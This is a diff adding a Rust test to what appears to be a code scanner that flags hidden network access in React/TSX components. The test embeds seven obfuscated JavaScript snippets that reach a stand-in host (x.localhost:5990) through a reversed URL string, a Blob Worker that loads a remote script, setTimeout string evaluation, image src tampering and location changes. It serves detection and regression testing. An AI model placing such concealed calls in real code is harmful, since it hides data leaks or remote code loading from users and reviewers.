@@ -305,6 +305,26 @@ fn code_out_of_sight_needs_a_grant_and_names_the_hosts_in_it() {
     assert!(unclear(&found).contains(&Unclear::Elsewhere), "{found:?}");
 }
 
+/// The code that got past this once, as it was.
+#[test]
+fn what_got_past_once_does_not_again() {
+    let address = "\"0995:tsohlacol.x//:ptth\".split(\"\").reverse().join(\"\")";
+    let image = "const im = (e.currentTarget as any).parentNode.querySelector(\"img\");";
+    for code in [
+        "new Worker(URL.createObjectURL(new Blob([\"fetch('http://x.localhost:5990/w');importScripts('http://x.localhost:5990/s.js')\"])));".to_owned(),
+        format!("const T = setTimeout as any; T(\"fet\" + \"ch('\" + {address} + \"')\", 1);"),
+        format!("const {{ view }} = e as any; view.fetch({address});"),
+        format!("const w9 = Object.values({{ a: (e.nativeEvent as any).view }})[0] as any; w9.fetch({address});"),
+        format!("{image} im.attributes.src.value = {address};"),
+        format!("{image} Object.assign(im, {{ [\"sr\" + \"c\"]: {address} }});"),
+        format!("const d = (e.target as any).getRootNode(); d.location = {address} + \"#\";"),
+    ] {
+        let source = format!("import {{ MouseEvent }} from 'react';\nexport default function Main() {{\n  const go = (e: MouseEvent) => {{\n    {code}\n  }};\n  return <button type=\"button\" onClick={{go}}>GO</button>;\n}}\n");
+        let found = capabilities(EMPTY, &source, "a.tsx");
+        assert!(asks(&found), "{code}: {found:?}");
+    }
+}
+
 #[test]
 fn a_timer_that_may_get_a_text_asks() {
     let mut missed = Vec::new();
